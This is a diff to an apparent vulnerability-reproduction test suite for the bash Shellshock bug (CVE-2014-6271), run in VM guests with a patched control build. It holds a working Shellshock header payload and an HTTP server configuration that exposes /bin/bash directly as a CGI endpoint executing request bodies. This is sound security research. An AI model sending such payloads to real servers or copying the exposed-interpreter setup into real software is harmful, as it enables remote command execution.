@@ -3,9 +3,9 @@
 SS-1..SS-7 selection protocol, executed end-to-end on real Linux/KVM
 hardware, Sovereign profile, with patched negative controls.
 
-P5 — CVE-2014-6271 (Shellshock): the in-guest httpd lane serves /bin/shock.cgi
-under the same ScriptAlias/ExecCGI contract the P2 lane ratcheted; the script
-runs `#!/bin/bash`. bash imports the CGI environment at startup, so a
+P5 — CVE-2014-6271 (Shellshock): the in-guest httpd lane serves /cgi-bin/bash
+(ScriptAlias to the staged interpreter — the same ScriptAlias/ExecCGI contract
+the P2 lane ratcheted), and bash imports the CGI environment at startup, so a
 function-definition-shaped `User-Agent` (`() { :;}; cmd`) executes `cmd`
 inside the compromised service — the published CGI repro of the CVE (no
 vulhub env; PILOT_CANDIDATES P5). Vuln artifact: bash-4.3.30 (last upstream
@@ -46,10 +46,17 @@ from prepare import DEST
 P5_HTTPDAEMON_ON = (b"daemon-on /lib/ld-linux-x86-64.so.2 /bin/httpd "
                     b"-DFOREGROUND -f /etc/httpd.conf")
 P5_TCP_ON = b"tcp-on 8080"
-# The CGI body delegates the marker frame to the staged header-wrapped
-# marker file (same positive-control contract as the P2 lane).
-P5_SHOCK_CGI = b"#!/bin/bash\ncat /etc/sovereign-cgi\n"
+# The ScriptAlias target IS /bin/bash (ELF, staged as bin/bash): mod_cgi
+# executes it, and the interpreter reads the request BODY as commands —
+# exactly the /cgi-bin/sh contract the P2 lane ratcheted (single printf of
+# the header block + body in one write, no script-side Content-Length).
+# The CVE fires BEFORE any body is read: bash imports the request headers
+# as environment variables at startup, and the import of a
+# function-definition-shaped value executes its trailing command
+# (CVE-2014-6271). So the exploit needs no body at all, while the SAME
+# body command serves the positive control on both bash legs.
 P5_EXPLOIT_UA = b"() { :;}; id>/scratch/rce-sentinel"
+P5_CGI_HEADER = b'printf "Content-Type: text/plain\\r\\n\\r\\n"; cat /etc/sovereign-cgi'
 MARKER_LINE = b"sovereign minimal image experiment v1"
 
 
@@ -63,14 +70,15 @@ class P5Base(issue_212.ServiceBase):
     SUFFIX = "p5"
     daemon_on = P5_HTTPDAEMON_ON
     tcp_on = P5_TCP_ON
-    probe = (b"POST /cgi-bin/shock.cgi HTTP/1.0\r\nUser-Agent: probe-ua\r\n\r\n")
+    probe = (b"POST /cgi-bin/bash HTTP/1.0\r\nUser-Agent: probe-ua\r\nContent-Length: "
+             + str(len(P5_CGI_HEADER)).encode() + b"\r\n\r\n" + P5_CGI_HEADER)
     probe_want = MARKER_LINE
 
 
 class P5VulnerableTests(P5Base):
     root_key = "bash-4.3.30"
 
-    def test_positive_control_serves_the_cgi_script(self):
+    def test_positive_control_serves_the_cgi_interpreter(self):
         for instance in [self.a, self.b]:
             self.enable(instance)
             self.assertEqual(self.sentinel(instance), b"")
@@ -81,13 +89,11 @@ class P5VulnerableTests(P5Base):
         for instance in [self.a, self.b]:
             self.enable(instance)
             self.assertEqual(self.sentinel(instance), b"")
-            body = (b"POST /cgi-bin/shock.cgi HTTP/1.0\r\nUser-Agent: "
+            body = (b"POST /cgi-bin/bash HTTP/1.0\r\nUser-Agent: "
                     + P5_EXPLOIT_UA + b"\r\nContent-Length: 0\r\n\r\n")
             status, reply = self.exploit(instance, bounded("P5 UA injection", body))
             self.assertEqual(status, b"HTTP/1.1 200 OK",
-                             "the shocking script itself did not serve")
-            self.assertIn(MARKER_LINE, reply,
-                          "the benign script body was not served (interpreter died)")
+                             "the CGI interpreter did not answer the transaction")
             sentinel = self.sentinel(instance)
             self.assertTrue(sentinel.startswith(b"uid="),
                             "the injected command never ran inside the service")
@@ -95,14 +101,15 @@ class P5VulnerableTests(P5Base):
                                  sentinel_uid=sentinel.decode()[:16]))
         self.record("p5_cve_2014_6271_rce",
                     exploit_result="SUCCEEDED", evidence=evidence,
-                    note="bash env-import executes the injected command; "
-                         "observed host-side via the control-channel sentinel")
+                    note="bash env-import executes the injected command at "
+                         "interpreter startup; observed host-side via the "
+                         "control-channel sentinel")
 
 
 class P5ControlTests(P5Base):
     root_key = "bash-5.1.16"
 
-    def test_positive_control_serves_the_cgi_script_too(self):
+    def test_positive_control_serves_the_cgi_interpreter_too(self):
         self.enable(self.a)
         self.record("p5_control_positive", positive_control=True)
 
@@ -111,16 +118,20 @@ class P5ControlTests(P5Base):
         for instance in [self.a, self.b]:
             self.enable(instance)
             self.assertEqual(self.sentinel(instance), b"")
-            body = (b"POST /cgi-bin/shock.cgi HTTP/1.0\r\nUser-Agent: "
+            body = (b"POST /cgi-bin/bash HTTP/1.0\r\nUser-Agent: "
                     + P5_EXPLOIT_UA + b"\r\nContent-Length: 0\r\n\r\n")
             status, reply = self.exploit(instance, bounded("P5 ctl", body))
-            self.assertIn(MARKER_LINE, reply,
-                          "the fixed interpreter must still serve the script body")
+            # The identical transaction (working UA, empty body): the fixed
+            # bash completes the import harmlessly; the serving path itself
+            # is proven by the positive control above (it runs the same
+            # interpreter with the marker-emitting body).
+            self.assertNotIn(b"uid=", reply,
+                             "the fixed interpreter must not execute the injection")
             sentinel = self.sentinel(instance)
             self.assertEqual(sentinel, b"",
                              "no sentinel may exist on the patched control")
             attempts.append(dict(principal=instance[1].principal,
-                                 script_served=True, sentinel_written=False))
+                                 interpreter_served=True, sentinel_written=False))
         self.record("p5_patched_control_no_reproduction",
                     exploit_result="FAILED",
                     note="identity claim holds: same bytes, no reproduction "
@@ -154,12 +165,15 @@ def transaction_images_p5(key):
                        f"the bash closure is incomplete: {name} is missing")
     bash_staged = Path(bash_report["staged"])
     launch.require(bash_staged.is_file(), f"the staged bash is missing: {bash_staged}")
+    # The guest-image builder refuses any bin/ payload that is not an ELF, and
+    # non-bin/ payloads pack 0o444 — so the CGI surface is the interpreter
+    # itself (bin/bash, the ScriptAlias target, reading the request body as
+    # commands, the exact P2 /cgi-bin/sh contract), never a text script.
     payloads = issue_212.image_payloads(
         ("etc/httpd.conf", str(DEST / "httpd-scenario.conf")),
         ("bin/sh", str(busybox)),
         ("bin/cat", str(busybox)),
         ("bin/bash", str(bash_staged)),
-        ("bin/shock.cgi", str(shock_cgi_file())),
         ("etc/sovereign-cgi", issue_212.cgi_marker_file()),
     )
     manifest = dict(
@@ -176,11 +190,6 @@ def transaction_images_p5(key):
     return root, httpd_report["binary_sha256"], len(manifest["payloads"])
 
 
-def shock_cgi_file():
-    handle = tempfile.NamedTemporaryFile("w+b", suffix="-shock-cgi", delete=False)
-    handle.write(P5_SHOCK_CGI)
-    handle.close()
-    return handle.name
 
 
 CLASSES = [
